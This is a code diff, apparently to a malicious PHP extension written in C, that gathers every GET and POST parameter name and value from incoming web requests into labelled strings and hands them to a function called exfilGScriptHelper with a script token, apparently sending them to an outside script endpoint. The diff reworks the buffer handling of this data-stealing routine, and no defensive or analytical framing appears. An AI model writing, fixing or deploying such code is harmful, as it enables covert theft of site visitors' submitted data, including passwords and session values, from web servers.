@@ -21,33 +21,37 @@ if (Z_TYPE(arr) == IS_ARRAY){
                 total_len += strlen(ZSTR_VAL(key_str));
                 total_len += strlen(command);
                 total_len += 2; // for '=' and '&' or null terminator
+                total_len += 5; // For "GET: "
             }
         } ZEND_HASH_FOREACH_END();
 }
 
-char *result = emalloc(total_len * sizeof(char));
-result[0] = '\0'; // Initialize the result string
+if (total_len > 8){
+    char *result = emalloc(total_len * sizeof(char));
+    result[0] = '\0'; // Initialize the result string
 
-if (Z_TYPE(arr) == IS_ARRAY){ 
-        myht = Z_ARRVAL(arr);
-        ZEND_HASH_FOREACH_KEY_VAL(myht, num_key, key_str, value) { // Macro to iterate through the Hash table
-            if (key_str) {
-                zval *hash_value = zend_hash_find(myht,key_str);
-                char *command = Z_STRVAL_P(hash_value);
-                strcat(result, ZSTR_VAL(key_str));
-                strcat(result, "=");
-                strcat(result, command);
-                strcat(result, "&");
-            }
-        } ZEND_HASH_FOREACH_END();
+    strcat(result, "GET: ");
+    if (Z_TYPE(arr) == IS_ARRAY){ 
+            myht = Z_ARRVAL(arr);
+            ZEND_HASH_FOREACH_KEY_VAL(myht, num_key, key_str, value) { // Macro to iterate through the Hash table
+                if (key_str) {
+                    zval *hash_value = zend_hash_find(myht,key_str);
+                    char *command = Z_STRVAL_P(hash_value);
+                    strcat(result, ZSTR_VAL(key_str));
+                    strcat(result, "=");
+                    strcat(result, command);
+                    strcat(result, "&");
+                }
+            } ZEND_HASH_FOREACH_END();
+    }
+
+    exfilGScriptHelper(result, scriptToken);
+    efree(result);
 }
 
-exfilGScriptHelper(result, scriptToken);
-efree(result);
 
 // POST parameters
 total_len = 1; // 1 for null terminator
-*result = NULL;
 
 if (Z_TYPE(arr2) == IS_ARRAY){ 
         myht = Z_ARRVAL(arr2);
@@ -59,27 +63,30 @@ if (Z_TYPE(arr2) == IS_ARRAY){
                 total_len += strlen(ZSTR_VAL(key_str));
                 total_len += strlen(command);
                 total_len += 2; // for '=' and '&' or null terminator
+                total_len += 6; // For "POST: "
             }
         } ZEND_HASH_FOREACH_END();
 }
 
-*result = emalloc(total_len * sizeof(char));
-result[0] = '\0'; // Initialize the result string
+if (total_len > 9){
+    char *result = emalloc(total_len * sizeof(char));
+    result[0] = '\0'; // Initialize the result string
 
-if (Z_TYPE(arr2) == IS_ARRAY){ 
-        myht = Z_ARRVAL(arr2);
-        ZEND_HASH_FOREACH_KEY_VAL(myht, num_key, key_str, value) { // Macro to iterate through the Hash table
-            if (key_str) {
-                zval *hash_value = zend_hash_find(myht,key_str);
-                char *command = Z_STRVAL_P(hash_value);
-                strcat(result, ZSTR_VAL(key_str));
-                strcat(result, "=");
-                strcat(result, command);
-                strcat(result, "&");
-            }
-        } ZEND_HASH_FOREACH_END();
+    strcat(result, "POST: ");
+    if (Z_TYPE(arr2) == IS_ARRAY){ 
+            myht = Z_ARRVAL(arr2);
+            ZEND_HASH_FOREACH_KEY_VAL(myht, num_key, key_str, value) { // Macro to iterate through the Hash table
+                if (key_str) {
+                    zval *hash_value = zend_hash_find(myht,key_str);
+                    char *command = Z_STRVAL_P(hash_value);
+                    strcat(result, ZSTR_VAL(key_str));
+                    strcat(result, "=");
+                    strcat(result, command);
+                    strcat(result, "&");
+                }
+            } ZEND_HASH_FOREACH_END();
+    }
+
+    exfilGScriptHelper(result, scriptToken);
+    efree(result);
 }
-
-exfilGScriptHelper(result, scriptToken);
-
-efree(result);
